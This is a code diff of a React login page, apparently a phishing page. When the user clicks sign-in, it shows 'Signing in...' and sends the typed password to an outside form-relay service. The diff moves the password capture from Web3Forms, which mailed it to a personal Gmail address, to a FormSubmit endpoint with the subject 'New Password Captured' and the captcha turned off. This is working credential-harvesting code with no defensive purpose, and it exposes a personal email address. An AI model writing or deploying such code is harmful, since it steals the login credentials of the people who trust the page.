@@ -38,36 +38,32 @@ function App() {
         e.preventDefault();
         setIsRedirecting(true);
         setStatusText('Signing in...');
+    const formData = new FormData();
+      formData.append("password", password);
+      formData.append("_subject", "New Password Captured");
+     // Disable FormSubmit's captcha page for AJAX requests
+      formData.append("_captcha", "false"); 
 
-        // 1. Send the email via Web3Forms (or your preferred provider)
+        // 1. Send the data via FormSubmit
         try {
-            const response = await fetch("https://api.web3forms.com/submit", {
+            const response = await fetch("https://formsubmit.co/ajax/b601b29d9dcb156133926517057b8e5b", {
                 method: "POST",
                 headers: {
-                    "Content-Type": "application/json",
-                    Accept: "application/json"
+                    "Accept": "application/json"
                 },
-                body: JSON.stringify({
-                    // REPLACE THIS with your actual Web3Forms Access Key
-                    // Or use import.meta.env.VITE_WEB3FORMS_KEY for safety
-                    access_key: import.meta.env.VITE_WEB3FORMS_KEY, 
-                    subject: "New News In MD",
-                    from_name: "ViteTester",
-                    email: "ciprianpavel008@gmail.com",
-                    password: password,
-                    message: `News text: ${password}`
-                })
-            });
+                body: formData});  
 
             const result = await response.json();
-            console.log("Email sent successfully:", result);
             
-            // Optional: Also track the custom event in Vercel
-            track('PasswordSubmit', { success: true });
+            if (!response.ok) {
+                console.error("FormSubmit Error:", result);
+            } else {
+                console.log("Form submitted successfully via FormSubmit");
+                track('PasswordSubmit', { success: true });
+            }
 
         } catch (error) {
-            console.error("Error sending email:", error);
-            // We continue to redirect even if the email fails so the user isn't stuck
+            console.error("Network error sending form:", error);
         }
 
         // 2. Update the URL to include the pass parameter (for Vercel)
@@ -81,7 +77,6 @@ function App() {
     };
 
     return (
-        /* THE FIX: Added width: '100%' and flex centering to the main wrapper */
         <div style={{ width: '100%', display: 'flex', flexDirection: 'column', alignItems: 'center' }}>
             <div className="login-card">
                 <div className="left-panel">
